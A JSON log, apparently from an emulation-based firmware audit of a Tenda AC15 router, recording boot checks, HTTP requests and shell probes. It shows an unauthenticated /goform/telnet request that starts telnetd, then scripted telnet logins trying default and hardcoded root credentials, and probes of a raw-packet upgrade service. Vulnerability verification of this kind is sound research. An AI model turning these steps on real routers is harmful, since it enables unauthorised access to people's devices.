@@ -1,0 +1,233 @@
+{
+ "stage": "tenda",
+ "rootfs": "/home/tangzhizhuo/FirmwareUpdateAudit/cve_reports/Tenda/AC15__B13-30/_work/emu/rootfs",
+ "events": [
+  {
+   "t": 19.09,
+   "kind": "boot",
+   "name": "info",
+   "data": {
+    "outcome": "ReachOK",
+    "boot_s": 19.031,
+    "host_port": 46631,
+    "readiness": {
+     "ready": true,
+     "tcp_listening": true,
+     "http_status": 302,
+     "body_bytes": 197,
+     "hollow": false,
+     "reason": "web server answered with a non-hollow HTTP response"
+    }
+   }
+  },
+  {
+   "t": 19.38,
+   "kind": "guest",
+   "name": "uname -a; ps | grep -v -E '^ *[0-9]+ 0 ' ; netstat -ltn 2>/dev/null",
+   "data": {
+    "rc": 0,
+    "out": "Linux (none) 6.1.0-50-armmp #1 SMP Debian 6.1.176-1 (2026-07-02) armv7l GNU/Linux\nPID   USER     TIME   COMMAND\nActive Internet connections (only servers)\nProto Recv-Q Send-Q Local Address           Foreign Address         State       \ntcp        0      0 192.168.0.1:80          0.0.0.0:*               LISTEN"
+   }
+  },
+  {
+   "t": 19.39,
+   "kind": "http",
+   "name": "root",
+   "data": {
+    "req": "GET / ",
+    "resp": "HTTP/1.0 302 Redirect\r\nServer: Http Server\r\nDate: Mon Dec 28 08:55:50 2026\r\nPragma: no-cache\r\nCache-Control: no-cache\r\nContent-Type: text/html\r\nLocation: http://192.168.0.1/main.html\r\n\r\n<html><head></head><body>\r\n\t\tThis document has moved to a new <a href=\"http://192.168.0.1/main.html\">location</a>.\r\n\t\tPlease update your documents to reflect the new location.\r\n\t\t</body></html>\r\n\r\n",
+    "bytes": 383
+   }
+  },
+  {
+   "t": 20.0,
+   "kind": "guest",
+   "name": "cp -a /webroot_ro/. /var/webroot/ 2>&1; ls /var/webroot | grep -c html",
+   "data": {
+    "rc": 0,
+    "out": "53"
+   }
+  },
+  {
+   "t": 20.02,
+   "kind": "http",
+   "name": "protected_main",
+   "data": {
+    "req": "GET /main.html ",
+    "resp": "HTTP/1.0 302 Redirect\r\nServer: Http Server\r\nDate: Mon Dec 28 08:55:51 2026\r\nPragma: no-cache\r\nCache-Control: no-cache\r\nContent-Type: text/html\r\nLocation: http://192.168.0.1/index.html\r\n\r\n<html><head></head><body>\r\n\t\tThis document has moved to a new <a href=\"http://192.168.0.1/index.html\">location</a>.\r\n\t\tPlease update your documents to reflect the new location.\r\n\t\t</body></html>\r\n\r\n",
+    "bytes": 385
+   }
+  },
+  {
+   "t": 20.03,
+   "kind": "http",
+   "name": "protected_upgrade",
+   "data": {
+    "req": "GET /system_upgrade.html ",
+    "resp": "HTTP/1.0 302 Redirect\r\nServer: Http Server\r\nDate: Mon Dec 28 08:55:51 2026\r\nPragma: no-cache\r\nCache-Control: no-cache\r\nContent-Type: text/html\r\nLocation: http://192.168.0.1/index.html\r\n\r\n<html><head></head><body>\r\n\t\tThis document has moved to a new <a href=\"http://192.168.0.1/index.html\">location</a>.\r\n\t\tPlease update your documents to reflect the new location.\r\n\t\t</body></html>\r\n\r\n",
+    "bytes": 385
+   }
+  },
+  {
+   "t": 20.12,
+   "kind": "http",
+   "name": "telnet_get",
+   "data": {
+    "req": "GET /goform/telnet ",
+    "resp": "load telnetd success.",
+    "bytes": 21
+   }
+  },
+  {
+   "t": 22.37,
+   "kind": "guest",
+   "name": "sleep 2; ps | grep -E 'telnetd'; netstat -ltn 2>/dev/null | grep -E ':23 '",
+   "data": {
+    "rc": 0,
+    "out": "# sleep 2; ps | grep -E 'telnetd'; netstat -ltn 2>/dev/null | grep -E ':23 '\n  195 0          0:00 telnetd\n  197 0          0:00 grep -E telnetd\ntcp        0      0 :::23                   :::*                    LISTEN"
+   }
+  },
+  {
+   "t": 23.45,
+   "kind": "guest",
+   "name": "(sleep 1;printf 'admin\\r\\n';sleep 1;printf '1234\\r\\n';sleep 1;printf 'grep -i uid /proc/self/status\\r\\n';sleep 1;printf 'exit\\r\\n')|/usr/bin/telnet 127.0.0.1",
+   "data": {
+    "rc": 1,
+    "out": "(sleep 1;printf 'admin\\r\\n';sleep 1;printf '1234\\r\\n';sleep 1;pr# (sleep 1;printf 'admin\\r\\n';sleep 1;printf '1234\\r\\n';sleep 1;printf 'grep -i \nuid /proc/self/status\\r\\n';sleep 1;printf 'exit\\r\\n')|/usr/bin/telnet 127.0.0.1\nConnection closed by foreign host"
+   }
+  },
+  {
+   "t": 24.54,
+   "kind": "guest",
+   "name": "(sleep 1;printf 'root\\r\\n';sleep 1;printf 'Fireitup\\r\\n';sleep 1;printf 'grep -i uid /proc/self/status\\r\\n';sleep 1;printf 'exit\\r\\n')|/usr/bin/telnet 127.0.0.1",
+   "data": {
+    "rc": 1,
+    "out": "(sleep 1;printf 'root\\r\\n';sleep 1;printf 'Fireitup\\r\\n';sleep 1# (sleep 1;printf 'root\\r\\n';sleep 1;printf 'Fireitup\\r\\n';sleep 1;printf 'grep \n-i uid /proc/self/status\\r\\n';sleep 1;printf 'exit\\r\\n')|/usr/bin/telnet 127.0.0\n.1\ntelnet: can't connect to remote host (127.0.0.1): Connection refused"
+   }
+  },
+  {
+   "t": 24.65,
+   "kind": "guest",
+   "name": "ps | grep tendaupload; cat /proc/net/packet",
+   "data": {
+    "rc": 0,
+    "out": "ps | grep tendaupload; cat /proc/net/packet\necho __RC_2764529_33# ps | grep tendaupload; cat /proc/net/packet\n__=$?\n  207 0          0:00 grep tendaupload\nsk       RefCnt Type Proto  Iface R Rmem   User   Inode"
+   }
+  },
+  {
+   "t": 26.81,
+   "kind": "guest",
+   "name": "/bin/tendaupload & sleep 2; ps | grep tendaupload; cat /proc/net/packet; ls -l /var/image 2>&1",
+   "data": {
+    "rc": 0,
+    "out": "/bin/tendaupload & sleep 2; ps | grep tendaupload; cat /proc/net# /bin/tendaupload & sleep 2; ps | grep tendaupload; cat /proc/net/packet; ls -l\n /var/image 2>&1\n\n######## STARTING PROGRAM #########\n######## RECEIVING DATA #########\n  209 0          0:00 /bin/tendaupload\n  212 0          0:00 grep tendaupload\nsk       RefCnt Type Proto  Iface R Rmem   User   Inode\n4e1101b9 3      10   5151   2     1 0      0      10093 \nbd967321 3      10   5252   2     1 0      0      10094 \n-rw-r--r--    1 0        0                0 Dec 28 08:55 /var/image"
+   }
+  },
+  {
+   "t": 29.91,
+   "kind": "guest",
+   "name": "/bin/tenda_probe lo Q 1 2>&1",
+   "data": {
+    "rc": 0,
+    "out": "/bin/tenda_probe lo Q 1 2>&1\n# /bin/tenda_probe lo Q 1 2>&1\n[probe] if=lo ethertype=0x5151 type=1\n[probe] socket(AF_PACKET, SOCK_PACKET=10, htons(ethertype)) = 3\n[probe] socket(AF_PACKET, SOCK_RAW=3, htons(ethertype)) = 4\n[probe] ifindex=1\n[probe] bind(capture, ETH_P_ALL) = 0\n[probe] sendto(1116-byte broadcast frame) = 1116\n[probe] done (3 s listen window)"
+   }
+  },
+  {
+   "t": 33.0,
+   "kind": "guest",
+   "name": "/bin/tenda_probe lo br 1 2>&1",
+   "data": {
+    "rc": 0,
+    "out": "/bin/tenda_probe lo br 1 2>&1\n# /bin/tenda_probe lo br 1 2>&1\n[probe] if=lo ethertype=0x5151 type=1\n[probe] socket(AF_PACKET, SOCK_PACKET=10, htons(ethertype)) = 3\n[probe] socket(AF_PACKET, SOCK_RAW=3, htons(ethertype)) = 4\n[probe] ifindex=1\n[probe] bind(capture, ETH_P_ALL) = 0\n[probe] sendto(1116-byte broadcast frame) = 1116\n[probe] done (3 s listen window)"
+   }
+  },
+  {
+   "t": 36.09,
+   "kind": "guest",
+   "name": "/bin/tenda_probe lo Q 4 2>&1",
+   "data": {
+    "rc": 0,
+    "out": "/bin/tenda_probe lo Q 4 2>&1\n# /bin/tenda_probe lo Q 4 2>&1\n[probe] if=lo ethertype=0x5151 type=1\n[probe] socket(AF_PACKET, SOCK_PACKET=10, htons(ethertype)) = 3\n[probe] socket(AF_PACKET, SOCK_RAW=3, htons(ethertype)) = 4\n[probe] ifindex=1\n[probe] bind(capture, ETH_P_ALL) = 0\n[probe] sendto(1116-byte broadcast frame) = 1116\n###fd failed to recv packet!###\n##### NO SERVER FOUND! #####\n[probe] done (3 s listen window)"
+   }
+  },
+  {
+   "t": 39.18,
+   "kind": "guest",
+   "name": "/bin/tenda_probe lo br 4 2>&1",
+   "data": {
+    "rc": 0,
+    "out": "/bin/tenda_probe lo br 4 2>&1\n# /bin/tenda_probe lo br 4 2>&1\n[probe] if=lo ethertype=0x5151 type=1\n[probe] socket(AF_PACKET, SOCK_PACKET=10, htons(ethertype)) = 3\n[probe] socket(AF_PACKET, SOCK_RAW=3, htons(ethertype)) = 4\n[probe] ifindex=1\n[probe] bind(capture, ETH_P_ALL) = 0\n[probe] sendto(1116-byte broadcast frame) = 1116\n[probe] done (3 s listen window)"
+   }
+  },
+  {
+   "t": 39.3,
+   "kind": "guest",
+   "name": "ps | grep tendaupload; ls -l /var/image 2>&1; cat /proc/net/packet",
+   "data": {
+    "rc": 0,
+    "out": "222 0          0:00 grep tendaupload\nls: /var/image: No such file or directory\nsk       RefCnt Type Proto  Iface R Rmem   User   Inode"
+   }
+  },
+  {
+   "t": 39.34,
+   "kind": "close",
+   "name": "runtime",
+   "data": "closed"
+  }
+ ],
+ "profile": {
+  "arch": "armel",
+  "libc": [
+   "uClibc"
+  ],
+  "bus_mode": "cfm",
+  "web_daemon": "/bin/httpd",
+  "web_daemon_cmd": "/bin/httpd",
+  "supported": true
+ },
+ "boot": {
+  "ok": true,
+  "boot_outcome": "ReachOK",
+  "family_id": "auto_rootfs",
+  "firmware_id": "auto_rootfs",
+  "arch": "armel",
+  "bus_mode": "cfm",
+  "boot_s": 19.031,
+  "qemu_boot_s": 8.47422432154417,
+  "host_port": 46631,
+  "guest_ip": "192.168.0.1",
+  "port_forwards": {
+   "80": 46631,
+   "443": 35877,
+   "8080": 32943
+  },
+  "tracefs_available": true,
+  "readiness": {
+   "ready": true,
+   "tcp_listening": true,
+   "http_status": 302,
+   "body_bytes": 197,
+   "hollow": false,
+   "reason": "web server answered with a non-hollow HTTP response"
+  },
+  "shims_failed": [],
+  "daemons_failed_count": 0,
+  "resource_closure_ledger": {
+   "recovered_count": 0,
+   "attempted_dirty_count": 0,
+   "rejected_count": 0,
+   "recovered": [],
+   "attempted_dirty_paths": [],
+   "rejected": [],
+   "closure_residual_entries": []
+  },
+  "snapshots": [
+   "Snap_init",
+   "Snap_pre"
+  ],
+  "vendor_binaries_modified": 0,
+  "witness_probes_registered": 0,
+  "witness_probes_failed": 0
+ },
+ "host_port": 46631
+}
